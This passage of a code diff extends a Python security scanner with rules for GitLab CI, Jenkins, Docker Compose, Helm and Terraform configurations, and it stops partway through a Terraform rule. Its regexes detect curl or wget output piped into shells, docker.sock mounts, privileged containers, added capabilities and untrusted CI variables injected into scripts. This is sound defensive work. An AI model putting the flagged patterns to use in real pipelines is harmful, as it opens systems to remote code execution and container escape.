@@ -7,13 +7,33 @@ CI/CD supply-chain artifacts (with optional `trivy config` bridge disabled by de
       * `cicd.gha.unpinned_third_party_action` (`medium`, MITRE `T1195.002`)
       * `cicd.gha.broad_write_all_permissions` (`high`, MITRE `T1098`)
       * `cicd.gha.remote_script_pipe_exec` (`high`, MITRE `T1059`)
-  - Dockerfiles & Kubernetes manifests (`dockerfile`, `kubernetes`):
+  - GitLab CI pipelines (`gitlab_ci`):
+      * `cicd.gitlab.script_injection` (`high`, MITRE `T1059`)
+      * `cicd.gitlab.remote_include` (`high`, MITRE `T1195.002`)
+      * `cicd.gitlab.privileged_runner_or_socket` (`high`, MITRE `T1611`)
+      * `cicd.gitlab.remote_script_pipe_exec` (`high`, MITRE `T1059`)
+  - Jenkins pipelines (`jenkins`):
+      * `cicd.jenkins.script_injection` (`high`, MITRE `T1059`)
+      * `cicd.jenkins.groovy_runtime_eval` (`high`, MITRE `T1059`)
+      * `cicd.jenkins.privileged_container_or_socket` (`high`, MITRE `T1611`)
+      * `cicd.jenkins.remote_script_pipe_exec` (`high`, MITRE `T1059`)
+      * `cicd.jenkins.unpinned_agent_image` (`medium`, MITRE `T1195.002`)
+  - Dockerfiles & Kubernetes/Helm manifests (`dockerfile`, `kubernetes`, `helm`):
       * `iac.container.privileged_or_host_escape` (`high`, MITRE `T1611`)
       * `iac.container.root_user_or_latest_tag` (`medium`, MITRE `T1610`)
       * `iac.container.remote_script_pipe_exec` (`high`, MITRE `T1059`)
+      * `iac.k8s.cluster_admin_binding` (`high`, MITRE `T1098`)
+      * `iac.helm.unpinned_chart_dependency` (`medium`, MITRE `T1195.002`)
+  - Docker Compose (`docker_compose`):
+      * `iac.compose.privileged_or_host_escape` (`high`, MITRE `T1611`)
+      * `iac.compose.root_user_or_latest_tag` (`medium`, MITRE `T1610`)
+      * `iac.compose.remote_script_pipe_exec` (`high`, MITRE `T1059`)
   - Terraform HCL/JSON (`terraform`):
       * `iac.tf.public_wildcard_ingress_or_iam` (`high`, MITRE `T1098`)
       * `iac.tf.unencrypted_storage_or_public_acl` (`medium`, MITRE `T1530`)
+      * `iac.tf.remote_module_unpinned` (`high`, MITRE `T1195.002`)
+      * `iac.tf.registry_module_unpinned` (`medium`, MITRE `T1195.002`)
+      * `iac.tf.provisioner_exec` (`high`, MITRE `T1059`)
 
 Zero hand-tuned weights, zero hardcoded TOOL_P90 floats, basename-only evidence (0 PII),
 strictly offline by default (`use_trivy=False`, zero network I/O in `--self-check`).
@@ -58,6 +78,8 @@ SCHEMA_VERSION = "rewb.iac_cicd_supplychain.v1"
 TOOL_NAME = "iac_cicd_supplychain_analyzer"
 
 _MAX_READ_BYTES = 2 * 1024 * 1024
+_MAX_SCAN_CHARS = _MAX_READ_BYTES
+_MAX_ITEMS = 8
 
 _PIPE_EXEC_RE = re.compile(
     r"(?:\b(?:curl|wget)\b[^\n|]{0,240}\|\s*(?:sudo\s+)?(?:sh|bash|zsh|ash|dash|python3?|pwsh|powershell)\b|"
@@ -70,8 +92,9 @@ _PIPE_EXEC_RE = re.compile(
 _DOCKER_REMOTE_ADD_RE = re.compile(r"^\s*ADD\s+(?:--\S+\s+)*https?://\S+", re.MULTILINE | re.IGNORECASE)
 _GHA_RUN_START_RE = re.compile(r"^([ \t]*)(?:-\s*)?run\s*:(.*)$")
 _GHA_SHELL_INJ_EXPR_RE = re.compile(
-    r"\$\{\{\s*(?:github\.event\.(?:issue|comment|discussion|pull_request|review|head_commit|commits)\b"
-    r"|github\.head_ref\b)"
+    r"\$\{\{\s*(?:github\.event\.(?:issue|issue_comment|comment|discussion|discussion_comment|pull_request|"
+    r"pull_request_target|pull_request_review|pull_request_review_comment|review|head_commit|commits|"
+    r"workflow_run|pages|release)\b|github\.head_ref\b)"
 )
 
 
@@ -99,12 +122,14 @@ def _has_gha_run_untrusted_expr(text: str) -> bool:
             run_indent = len(m.group(1))
     return False
 _GHA_USES_RE = re.compile(r"^\s*-?\s*uses\s*:\s*['\"]?([A-Za-z0-9_.-]+/[A-Za-z0-9_./-]+)@([^\s#'\"]+)", re.MULTILINE)
+_GHA_USES_DOCKER_RE = re.compile(r"^\s*-?\s*uses\s*:\s*['\"]?docker://([^\s'\"]+)", re.MULTILINE)
 _SHA40_RE = re.compile(r"^[0-9a-fA-F]{40}$")
 _GHA_PRT_RE = re.compile(r"\bpull_request_target\b")
 _GHA_UNTRUSTED_CTX_RE = re.compile(
-    r"(?:github\.event\.pull_request\.(?:head\.(?:sha|ref|repo)|title|body)|"
-    r"github\.head_ref|"
-    r"github\.event\.(?:issue|comment|discussion)\.(?:title|body))"
+    r"(?:github\.event\.(?:issue|issue_comment|comment|discussion|discussion_comment|pull_request|"
+    r"pull_request_target|review|workflow_run|pages|release)\."
+    r"(?:head\.(?:sha|ref|repo)|head_commit|title|body|head_branch|message)|"
+    r"github\.head_ref\b)"
 )
 _GHA_WRITE_ALL_RE = re.compile(r"^\s*permissions\s*:\s*write-all\b", re.MULTILINE)
 _GHA_ID_TOKEN_WRITE_RE = re.compile(r"^\s*id-token\s*:\s*write\b", re.MULTILINE)
@@ -125,7 +150,12 @@ _K8S_PRIV_RE = re.compile(
     r"\bhostIPC\s*:\s*true\b|/var/run/docker\.sock|\bSYS_ADMIN\b|\ballowPrivilegeEscalation\s*:\s*true\b)",
     re.IGNORECASE,
 )
-_K8S_HOSTPATH_ROOT_RE = re.compile(r"hostPath\s*:[\s\S]{0,120}?path\s*:\s*['\"]?/(?:\s|$|['\"])")
+_K8S_HOSTPATH_RE = re.compile(r"\bhostPath\s*:[\s\S]{0,160}?\bpath\s*:\s*['\"]?[^\s'\"}]+")
+_K8S_CAPS_RE = re.compile(
+    r"\bcapabilities\s*:[\s\S]{0,80}?\badd\s*:[\s\S]{0,80}?-\s*['\"]?(?:ALL|SYS_ADMIN|SYS_PTRACE|NET_ADMIN)\b",
+    re.IGNORECASE,
+)
+_K8S_CLUSTER_ADMIN_RE = re.compile(r"\bcluster-admin\b", re.IGNORECASE)
 _K8S_ROOT_USER_RE = re.compile(r"\brunAsUser\s*:\s*0\b")
 _K8S_LATEST_IMAGE_RE = re.compile(r"^\s*-?\s*image\s*:\s*['\"]?([^\s'\"]+:latest)['\"]?", re.MULTILINE)
 
@@ -136,8 +166,12 @@ _TF_SG_RULE_RE = re.compile(r'\bresource\s+"aws_security_group_rule"\s+"[^"]*"\s
 _TF_VPC_INGRESS_RULE_RE = re.compile(r'\bresource\s+"aws_vpc_security_group_ingress_rule"\s+"[^"]*"\s*\{')
 _TF_AZURE_NSG_RE = re.compile(r'\bresource\s+"azurerm_network_security_rule"\s+"[^"]*"\s*\{')
 _TF_GCP_FW_RE = re.compile(r'\bresource\s+"google_compute_firewall"\s+"[^"]*"\s*\{')
-_TF_WILDCARD_IAM_ACTION_RE = re.compile(r"""(?:Action|actions)\s*[:=]\s*\[?\s*["']\*["']""")
-_TF_WILDCARD_IAM_RES_RE = re.compile(r"""(?:Resource|resources)\s*[:=]\s*\[?\s*["']\*["']""")
+_TF_WILDCARD_IAM_ACTION_RE = re.compile(
+    r"""(?:Action|actions)\\?["']?\s*[:=]\s*\[?\s*\\?["']\*\\?["']"""
+)
+_TF_WILDCARD_IAM_RES_RE = re.compile(
+    r"""(?:Resource|resources)\\?["']?\s*[:=]\s*\[?\s*\\?["']\*\\?["']"""
+)
 _TF_PUBLIC_ACL_RE = re.compile(
     r"""(?:\bacl\s*=\s*["'](?:public-read(?:-write)?|authenticated-read)["']|"""
     r"""\b(?:block_public_acls|ignore_public_acls|block_public_policy|restrict_public_buckets)\s*=\s*false\b|"""
@@ -163,6 +197,84 @@ _TF_POLICY_PUB_PRINCIPAL_RE = re.compile(
     re.IGNORECASE,
 )
 _TF_POLICY_CONDITION_RE = re.compile(r"""["']Condition["']\s*:""", re.IGNORECASE)
+
+_TF_MODULE_RE = re.compile(r'\bmodule\s+"([^"]+)"\s*\{')
+_TF_SOURCE_RE = re.compile(r'\bsource\s*=\s*"([^"]+)"')
+_TF_VERSION_RE = re.compile(r'\bversion\s*=\s*"([^"]+)"')
+_TF_REMOTE_SOURCE_RE = re.compile(
+    r"^(?:git::|hg::|http://|https://|ssh://|git@|github\.com/|bitbucket\.org/|gitlab\.com/|s3::|gcs::)",
+    re.IGNORECASE,
+)
+_TF_LOCAL_SOURCE_RE = re.compile(r"^(?:\.{1,2}[/\\]|/)")
+_TF_PINNED_REF_RE = re.compile(r"[?&]ref=[0-9a-fA-F]{40}(?:&|$)")
+_TF_PROVISIONER_EXEC_RE = re.compile(r'\bprovisioner\s+"(?:local-exec|remote-exec)"', re.IGNORECASE)
+
+_COMPOSE_SERVICES_RE = re.compile(r"^services\s*:\s*$", re.MULTILINE)
+_COMPOSE_WORKLOAD_RE = re.compile(r"^\s+(?:image|build)\s*:", re.MULTILINE)
+_COMPOSE_PRIV_RE = re.compile(
+    r"(?:\bprivileged\s*:\s*true\b|"
+    r"\bnetwork_mode\s*:\s*['\"]?host\b|"
+    r"\bpid\s*:\s*['\"]?host\b|"
+    r"\bipc\s*:\s*['\"]?host\b|"
+    r"\buserns_mode\s*:\s*['\"]?host\b|"
+    r"/var/run/docker\.sock|"
+    r"\b(?:CAP_SYS_ADMIN|SYS_PTRACE|NET_ADMIN)\b|"
+    r"\bseccomp\s*:\s*['\"]?unconfined\b|"
+    r"\bapparmor\s*:\s*['\"]?unconfined\b|"
+    r"\bcap_add\s*:\s*(?:\[\s*)?['\"]?(?:ALL|SYS_ADMIN)\b|"
+    r"\bcap_add\s*:[\s\S]{0,40}?-\s*['\"]?(?:ALL|SYS_ADMIN)\b)",
+    re.IGNORECASE,
+)
+_COMPOSE_IMAGE_RE = re.compile(r"^\s*image\s*:\s*['\"]?([^\s'\"#]+)", re.MULTILINE)
+_COMPOSE_ROOT_USER_RE = re.compile(
+    r"^\s*user\s*:\s*['\"]?(?:root|0(?::0)?)['\"]?\s*$", re.MULTILINE | re.IGNORECASE
+)
+
+_GITLAB_SCRIPT_START_RE = re.compile(r"^([ \t]*)(?:-\s*)?(?:before_script|script|after_script)\s*:(.*)$")
+_GITLAB_UNTRUSTED_VAR_RE = re.compile(
+    r"\$\{?\s*CI_(?:COMMIT_(?:MESSAGE|TITLE|DESCRIPTION|REF_NAME|BRANCH)|"
+    r"MERGE_REQUEST_(?:TITLE|DESCRIPTION|SOURCE_BRANCH_NAME)|"
+    r"EXTERNAL_PULL_REQUEST_SOURCE_BRANCH_NAME|TRIGGER_PAYLOAD|TRIGGER_SOURCE_BRANCH)\b"
+)
+_GITLAB_REMOTE_INCLUDE_RE = re.compile(
+    r"(?:\bremote\s*:\s*['\"]?https?://|"
+    r"\binclude\s*:\s*['\"]?https?://|"
+    r"^\s*-\s*['\"]?https?://[^\s'\"]+)",
+    re.MULTILINE | re.IGNORECASE,
+)
+_GITLAB_PROJECT_INCLUDE_RE = re.compile(r"\bproject\s*:\s*['\"]?[^\s'\"]+", re.IGNORECASE)
+_GITLAB_REF_RE = re.compile(r"^\s*ref\s*:", re.MULTILINE)
+_GITLAB_PRIV_RE = re.compile(
+    r"(?:/var/run/docker\.sock|\bprivileged\s*[:=]\s*true\b|\bdocker:dind\b|--privileged\b)",
+    re.IGNORECASE,
+)
+
+_JENKINS_PIPELINE_RE = re.compile(r"\bpipeline\s*\{")
+_JENKINS_AGENT_RE = re.compile(r"\b(?:agent|stages)\b")
+_JENKINS_NODE_STAGE_RE = re.compile(r"\bnode\s*\(")
+_JENKINS_STAGE_RE = re.compile(r"\bstage\s*\(")
+_JENKINS_SHELL_INJ_RE = re.compile(
+    r"\b(?:sh|bat|powershell|pwsh)\b[\s\S]{0,240}?"
+    r"(?:\$\{?\s*(?:params\b|env\b|CHANGE_[A-Za-z_]+|GIT_[A-Za-z_]+|BRANCH_[A-Za-z_]+|ghprb\w*|BUILD_[A-Za-z_]+)|"
+    r"\$params\b|\$env\b)",
+    re.IGNORECASE,
+)
+_JENKINS_GROOVY_EVAL_RE = re.compile(
+    r"(?:@Grab\b|\bGroovyShell\b|\bevaluate\s*\(|\bEval\.(?:me|xy|x)\b|"
+    r"\.execute\s*\(\s*\)|\bJenkins\.instance\b)"
+)
+_JENKINS_IMAGE_RE = re.compile(r"(?:\bimage\s*[:=]?\s*|\bdocker\.image\(\s*)['\"]([^'\"]+)['\"]")
+_JENKINS_PRIV_RE = re.compile(
+    r"(?:/var/run/docker\.sock|--privileged\b|\bprivileged\s*[:=]\s*true\b)",
+    re.IGNORECASE,
+)
+
+_HELM_TEMPLATE_RE = re.compile(
+    r"\{\{[- ]?\s*(?:\.Values\b|\.Release\b|\.Chart\b|\binclude\b|\btemplate\b|\btoYaml\b|\brequired\b)"
+)
+_HELM_CHART_DEP_NAME_RE = re.compile(r"^\s*-\s*name\s*:", re.MULTILINE)
+_HELM_DEP_REPO_RE = re.compile(r"^\s*repository\s*:\s*['\"]?([^\s'\"]+)", re.MULTILINE)
+_HELM_DEP_VERSION_RE = re.compile(r"^\s*version\s*:\s*['\"]?([^\s'\"]+)", re.MULTILINE)
 
 
 def _strip_hash_comments(text: str, *, allow_slash_comments: bool = False) -> str:
@@ -200,9 +312,12 @@ def _strip_hash_comments(text: str, *, allow_slash_comments: bool = False) -> st
             i = end + 2
             continue
 
-        if (allow_slash_comments and ch == "/" and nxt == "/") or (
-            ch == "#" and (at_line_start or text[i - 1] in (" ", "\t"))
-        ):
+        if (
+            allow_slash_comments
+            and ch == "/"
+            and nxt == "/"
+            and not (i > 0 and text[i - 1] in ":/")
+        ) or (ch == "#" and (at_line_start or text[i - 1] in (" ", "\t"))):
             nl = text.find("\n", i)
             if nl == -1:
                 break
@@ -325,6 +440,110 @@ def _has_tf_public_s3_policy(text: str) -> bool:
     return False
 
 
+def _image_ref_is_unpinned(img: str) -> bool:
+    """Return True when a container image reference floats (no tag/digest or ':latest')."""
+    low = img.strip().strip("'\"").lower()
+    if not low or low == "scratch":
+        return False
+    if "@sha256:" in low:
+        return False
+    last_segment = low.rsplit("/", 1)[-1]
+    if ":" in last_segment:
+        return last_segment.endswith(":latest")
+    return True
+
+
+def _has_gitlab_script_untrusted_var(text: str) -> bool:
+    """Linear scanner for untrusted GitLab CI variables interpolated inside script blocks."""
+    in_script = False
+    script_indent = 0
+    for line in text.splitlines():
+        if in_script:
+            stripped = line.lstrip(" \t")
+            if not stripped:
+                continue
+            cur_indent = len(line) - len(stripped)
+            if cur_indent > script_indent or (
+                cur_indent == script_indent and stripped.startswith("-")
+            ):
+                if _GITLAB_UNTRUSTED_VAR_RE.search(stripped):
+                    return True
+                continue
+            in_script = False
+        m = _GITLAB_SCRIPT_START_RE.match(line)
+        if m:
+            tail = m.group(2).strip()
+            if _GITLAB_UNTRUSTED_VAR_RE.search(tail):
+                return True
+            in_script = True
+            script_indent = len(m.group(1))
+    return False
+
+
+def _find_tf_unpinned_modules(text: str) -> tuple[list[str], list[str]]:
+    """Return (remote_unpinned, registry_unpinned) Terraform module names, bounded."""
+    remote_unpinned: list[str] = []
+    registry_unpinned: list[str] = []
+    seen = 0
+    for m in _TF_MODULE_RE.finditer(text):
+        seen += 1
+        if seen > 64:
+            break
+        name = m.group(1)
+        blk = _extract_balanced_block(text, m.end() - 1)
+        src_m = _TF_SOURCE_RE.search(blk)
+        if not src_m:
+            continue
+        src = src_m.group(1).strip()
+        if _TF_LOCAL_SOURCE_RE.match(src):
+            continue
+        ver_m = _TF_VERSION_RE.search(blk)
+        version = ver_m.group(1).strip() if ver_m else ""
+        if _TF_REMOTE_SOURCE_RE.match(src):
+            if not _TF_PINNED_REF_RE.search(src):
+                remote_unpinned.append(name)
+        elif not version or version in {"*", "latest"} or version.startswith(">="):
+            registry_unpinned.append(name)
+        if len(remote_unpinned) >= _MAX_ITEMS and len(registry_unpinned) >= _MAX_ITEMS:
+            break
+    return remote_unpinned[:_MAX_ITEMS], registry_unpinned[:_MAX_ITEMS]
+
+
+def _find_helm_unpinned_deps(text: str) -> list[str]:
+    """Return unpinned remote Helm chart dependencies from Chart.yaml text, bounded."""
+    starts: list[int] = []
+    for match in _HELM_CHART_DEP_NAME_RE.finditer(text):
+        starts.append(match.start())
+        if len(starts) >= _MAX_ITEMS * 4 + 1:
+            break
+    unpinned: list[str] = []
+    for idx, start in enumerate(starts):
+        if len(unpinned) >= _MAX_ITEMS:
+            break
+        if idx + 1 < len(starts):
+            chunk = text[start : starts[idx + 1]]
+        else:
+            # last dependency block stops at the next non-indented key if present
+            tail = text[start:]
+            stop = re.search(r"\n[A-Za-z_][\w-]*\s*:", tail)
+            chunk = tail[: stop.start()] if stop else tail
+        name_m = re.search(r"-\s*name\s*:\s*['\"]?([^\s'\"]+)", chunk)
+        repo_m = _HELM_DEP_REPO_RE.search(chunk)
+        if not repo_m:
+            continue
+        repo = repo_m.group(1).strip()
+        if repo.startswith(("file://", "./", "../")):
+            continue
+        if not re.match(r"^(?:https?://|git\+|git@|oci://|ssh://|github\.com/|gitlab\.com/)", repo, re.IGNORECASE):
+            continue
+        ver_m = _HELM_DEP_VERSION_RE.search(chunk)
+        ver = ver_m.group(1).strip() if ver_m else ""
+        if not ver or ver in {"*", "latest"} or ver.startswith(">="):
+            dep_name = name_m.group(1) if name_m else "dependency"
+            unpinned.append(f"{dep_name}@{repo}")
+    return unpinned
+
+
 def _safe_basename(path_or_name: str | Path) -> str:
     raw = str(path_or_name or "artifact")
     base = Path(raw.replace("\\", "/")).name
@@ -356,6 +575,7 @@ def discover_zizmor_binary() -> str | None:
 def classify_iac_artifact(path: str | Path, *, content: str | None = None) -> str:
     """Classify an artifact path/content into an IaC/CI-CD family or `'not_iac'`."""
     raw_str = str(path or "").replace("\\", "/")
+    low_path = raw_str.lower()
     p = Path(raw_str)
     name_low = p.name.lower()
     suffix_low = p.suffix.lower()
@@ -364,25 +584,56 @@ def classify_iac_artifact(path: str | Path, *, content: str | None = None) -> st
         return "dockerfile"
     if suffix_low == ".tf" or name_low.endswith(".tf.json"):
         return "terraform"
+    if name_low == "jenkinsfile" or name_low.startswith("jenkinsfile.") or name_low.endswith(".jenkinsfile"):
+        return "jenkins"
+    if name_low in (".gitlab-ci.yml", ".gitlab-ci.yaml"):
+        return "gitlab_ci"
+    if name_low in ("docker-compose.yml", "docker-compose.yaml", "compose.yml", "compose.yaml") or (
+        name_low.startswith(("docker-compose.", "compose.")) and suffix_low in (".yml", ".yaml")
+    ):
+        return "docker_compose"
+    if name_low == "chart.yaml":
+        return "helm"
 
     if suffix_low in (".yml", ".yaml"):
-        if ".github/workflows/" in raw_str.lower():
+        if ".github/workflows/" in low_path:
             return "github_actions"
+        if name_low == "values.yaml" and (p.parent / "Chart.yaml").is_file():
+            return "helm"
         text = content
-        if text is None and Path(path).is_file():
+        if text is None and p.is_file():
             try:
-                text = Path(path).read_bytes()[:65536].decode("utf-8", errors="ignore")
+                text = p.read_bytes()[:65536].decode("utf-8", errors="ignore")
             except OSError:
                 text = ""
         if text:
-            if _K8S_API_RE.search(text) and _K8S_KIND_RE.search(text):
+            is_k8s = bool(_K8S_API_RE.search(text) and _K8S_KIND_RE.search(text))
+            is_helm_template = bool(_HELM_TEMPLATE_RE.search(text))
+            in_templates_dir = "/templates/" in low_path
+            if is_k8s:
+                if is_helm_template or in_templates_dir:
+                    return "helm"
                 return "kubernetes"
+            if is_helm_template and in_templates_dir:
+                return "helm"
             if (
                 re.search(r"^\s*['\"]?on['\"]?\s*:", text, re.MULTILINE)
                 and re.search(r"^\s*jobs\s*:", text, re.MULTILINE)
                 and "runs-on:" in text
             ):
                 return "github_actions"
+            has_gitlab_script = re.search(
+                r"^\s*(?:script|before_script|after_script)\s*:", text, re.MULTILINE
+            ) is not None
+            has_gitlab_trigger = re.search(r"^\s*(?:stages|include)\s*:", text, re.MULTILINE) is not None
+            if has_gitlab_script and has_gitlab_trigger:
+                return "gitlab_ci"
+            if _COMPOSE_SERVICES_RE.search(text) and _COMPOSE_WORKLOAD_RE.search(text):
+                return "docker_compose"
+            if _JENKINS_PIPELINE_RE.search(text) and _JENKINS_AGENT_RE.search(text):
+                return "jenkins"
+            if _JENKINS_NODE_STAGE_RE.search(text) and _JENKINS_STAGE_RE.search(text):
+                return "jenkins"
     return "not_iac"
 
 
@@ -419,8 +670,15 @@ def _analyze_gha(text: str, safe_name: str) -> list[dict[str, Any]]:
         action_name, ref = match.group(1), match.group(2)
         if not _SHA40_RE.match(ref):
             unpinned.append(f"{action_name}@{ref}")
-            if len(unpinned) >= 8:
+            if len(unpinned) >= _MAX_ITEMS:
                 break
+    if len(unpinned) < _MAX_ITEMS:
+        for match in _GHA_USES_DOCKER_RE.finditer(text):
+            docker_ref = match.group(1).strip()
+            if "@sha256:" not in docker_ref.lower():
+                unpinned.append(f"docker://{docker_ref}")
+                if len(unpinned) >= _MAX_ITEMS:
+                    break
     if unpinned:
         findings.append({
             "rule": "cicd.gha.unpinned_third_party_action",
@@ -506,14 +764,17 @@ def _analyze_dockerfile(text: str, safe_name: str) -> list[dict[str, Any]]:
 
 def _analyze_kubernetes(text: str, safe_name: str) -> list[dict[str, Any]]:
     findings: list[dict[str, Any]] = []
-    if _K8S_PRIV_RE.search(text) or _K8S_HOSTPATH_ROOT_RE.search(text):
+    if _K8S_PRIV_RE.search(text) or _K8S_HOSTPATH_RE.search(text) or _K8S_CAPS_RE.search(text):
         findings.append({
             "rule": "iac.container.privileged_or_host_escape",
             "severity": "high",
             "mitre": ["T1611"],
             "tool": TOOL_NAME,
             "artifact": safe_name,
-            "message": "Kubernetes manifest enables privileged container, host namespace sharing, or host root mount.",
+            "message": (
+                "Kubernetes manifest enables privileged container, host namespace sharing, "
+                "docker.sock, added capabilities, or a hostPath mount."
+            ),
             "evidence": {"kind": "kubernetes"},
         })
 
@@ -530,6 +791,17 @@ def _analyze_kubernetes(text: str, safe_name: str) -> list[dict[str, Any]]:
             "evidence": {"run_as_root": has_root, "latest_images": latest_imgs},
         })
 
+    if _K8S_CLUSTER_ADMIN_RE.search(text):
+        findings.append({
+            "rule": "iac.k8s.cluster_admin_binding",
+            "severity": "high",
+            "mitre": ["T1098"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "Kubernetes manifest binds or references the cluster-admin cluster role.",
+            "evidence": {"kind": "kubernetes"},
+        })
+
     if _PIPE_EXEC_RE.search(text):
         findings.append({
             "rule": "iac.container.remote_script_pipe_exec",
@@ -543,10 +815,196 @@ def _analyze_kubernetes(text: str, safe_name: str) -> list[dict[str, Any]]:
     return findings
 
 
+def _analyze_helm(text: str, safe_name: str) -> list[dict[str, Any]]:
+    findings = _analyze_kubernetes(text, safe_name)
+    unpinned_deps = _find_helm_unpinned_deps(text)
+    if unpinned_deps:
+        findings.append({
+            "rule": "iac.helm.unpinned_chart_dependency",
+            "severity": "medium",
+            "mitre": ["T1195.002"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "Helm Chart dependency references a remote repository without a pinned version.",
+            "evidence": {"unpinned_dependencies": unpinned_deps},
+        })
+    return findings
+
+
+def _analyze_docker_compose(text: str, safe_name: str) -> list[dict[str, Any]]:
+    findings: list[dict[str, Any]] = []
+    if _COMPOSE_PRIV_RE.search(text):
+        findings.append({
+            "rule": "iac.compose.privileged_or_host_escape",
+            "severity": "high",
+            "mitre": ["T1611"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": (
+                "Docker Compose service enables privileged mode, host namespaces, "
+                "docker.sock mount, unconfined security profile, or elevated capabilities."
+            ),
+            "evidence": {"kind": "docker_compose"},
+        })
+
+    images: list[str] = []
+    for m in _COMPOSE_IMAGE_RE.finditer(text):
+        images.append(m.group(1).strip().strip("'\""))
+        if len(images) >= 64:
+            break
+    unpinned = [img for img in images if _image_ref_is_unpinned(img)][: _MAX_ITEMS]
+    runs_as_root = bool(_COMPOSE_ROOT_USER_RE.search(text))
+    if unpinned or runs_as_root:
+        findings.append({
+            "rule": "iac.compose.root_user_or_latest_tag",
+            "severity": "medium",
+            "mitre": ["T1610"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "Docker Compose service runs as root or uses an unpinned/latest image reference.",
+            "evidence": {"unpinned_images": unpinned, "runs_as_root": runs_as_root},
+        })
+
+    if _PIPE_EXEC_RE.search(text):
+        findings.append({
+            "rule": "iac.compose.remote_script_pipe_exec",
+            "severity": "high",
+            "mitre": ["T1059"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "Docker Compose definition pipes remote curl/wget payload into a shell.",
+            "evidence": {"kind": "docker_compose"},
+        })
+    return findings
+
+
+def _analyze_gitlab(text: str, safe_name: str) -> list[dict[str, Any]]:
+    findings: list[dict[str, Any]] = []
+    if _has_gitlab_script_untrusted_var(text):
+        findings.append({
+            "rule": "cicd.gitlab.script_injection",
+            "severity": "high",
+            "mitre": ["T1059"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "GitLab CI script block interpolates untrusted commit/MR/trigger context.",
+            "evidence": {"kind": "gitlab_ci"},
+        })
+
+    remote_include = bool(_GITLAB_REMOTE_INCLUDE_RE.search(text))
+    project_unpinned = bool(_GITLAB_PROJECT_INCLUDE_RE.search(text)) and not bool(
+        _GITLAB_REF_RE.search(text)
+    )
+    if remote_include or project_unpinned:
+        findings.append({
+            "rule": "cicd.gitlab.remote_include",
+            "severity": "high",
+            "mitre": ["T1195.002"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "GitLab CI includes remote pipeline definitions or an unpinned project include.",
+            "evidence": {
+                "remote_url_include": remote_include,
+                "project_include_without_ref": project_unpinned,
+            },
+        })
+
+    if _GITLAB_PRIV_RE.search(text):
+        findings.append({
+            "rule": "cicd.gitlab.privileged_runner_or_socket",
+            "severity": "high",
+            "mitre": ["T1611"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "GitLab CI enables privileged Docker-in-Docker, --privileged, or docker.sock access.",
+            "evidence": {"kind": "gitlab_ci"},
+        })
+
+    if _PIPE_EXEC_RE.search(text):
+        findings.append({
+            "rule": "cicd.gitlab.remote_script_pipe_exec",
+            "severity": "high",
+            "mitre": ["T1059"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "GitLab CI script pipes remote curl/wget payload directly into a shell.",
+            "evidence": {"kind": "gitlab_ci"},
+        })
+    return findings
+
+
+def _analyze_jenkins(text: str, safe_name: str) -> list[dict[str, Any]]:
+    findings: list[dict[str, Any]] = []
+    if _JENKINS_SHELL_INJ_RE.search(text):
+        findings.append({
+            "rule": "cicd.jenkins.script_injection",
+            "severity": "high",
+            "mitre": ["T1059"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "Jenkins shell step interpolates untrusted params/env/build context.",
+            "evidence": {"kind": "jenkins"},
+        })
+
+    if _JENKINS_GROOVY_EVAL_RE.search(text):
+        findings.append({
+            "rule": "cicd.jenkins.groovy_runtime_eval",
+            "severity": "high",
+            "mitre": ["T1059"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "Jenkinsfile performs dynamic Groovy evaluation or fetches code at runtime.",
+            "evidence": {"kind": "jenkins"},
+        })
+
+    if _JENKINS_PRIV_RE.search(text):
+        findings.append({
+            "rule": "cicd.jenkins.privileged_container_or_socket",
+            "severity": "high",
+            "mitre": ["T1611"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "Jenkinsfile requests a privileged container or host docker.sock mount.",
+            "evidence": {"kind": "jenkins"},
+        })
+
+    unpinned: list[str] = []
+    for m in _JENKINS_IMAGE_RE.finditer(text):
+        img = m.group(1).strip()
+        if _image_ref_is_unpinned(img):
+            unpinned.append(img)
+            if len(unpinned) >= _MAX_ITEMS:
+                break
+    if unpinned:
+        findings.append({
+            "rule": "cicd.jenkins.unpinned_agent_image",
+            "severity": "medium",
+            "mitre": ["T1195.002"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "Jenkins agent/docker image reference is unpinned (no digest or ':latest').",
+            "evidence": {"unpinned_images": unpinned},
+        })
+
+    if _PIPE_EXEC_RE.search(text):
+        findings.append({
+            "rule": "cicd.jenkins.remote_script_pipe_exec",
+            "severity": "high",
+            "mitre": ["T1059"],
+            "tool": TOOL_NAME,
+            "artifact": safe_name,
+            "message": "Jenkinsfile pipes remote curl/wget payload directly into a shell.",
+            "evidence": {"kind": "jenkins"},
+        })
+    return findings
+
+
 def _analyze_terraform(text: str, safe_name: str) -> list[dict[str, Any]]:
     findings: list[dict[str, Any]] = []
     public_ingress = _has_tf_public_ingress(text)
-    wildcard_iam = bool(_TF_WILDCARD_IAM_ACTION_RE.search(text) and _TF_WILDCARD_IAM_RES_RE.search(text))
+    wildcard_action = bool(_TF_WILDCARD_IAM_ACTION_RE.search(text))
+    wildcard_resource = bool(_TF_WILDCARD_IAM_RES_RE.search(text))
+    wildcard_iam = wildcard_action
     if public_ingress or wildcard_iam:
         findings.append({
             "rule": "iac.tf.public_wildcard_ingress_or_iam",
@@ -555,7 +1013,45 @@ def _analyze_terraform(text: str, safe_name: str) -> list[dict[str, Any]]:
             "tool": TOOL_NAME,
             "artifact": safe_name,
             "message": "Terraform defines 0.0.0.0/0 public ingress or wildcard IAM Action/Resource '*'.",
-            "evidence": {"public_ingress": public_ingress, "wildcard_iam": wildcard_iam},
+            "evidence": {
+                "public_ingress": public_ingress,
+                "wildcard_iam": wildcard_iam,
+                "wildcard_iam_action": wildcard_action,
+                "wildcard_iam_resource": wildcard_resource,
+            },
+        })
+
+    remote_modules, registry_modules = _find_tf_unpinned_modules(text)
+    if remote_modules:
+        findings.append({
+            "rule": "iac.tf.remote_module_unpinned",
+            "severity": "high",
+            "mitre": ["T1195.002"],
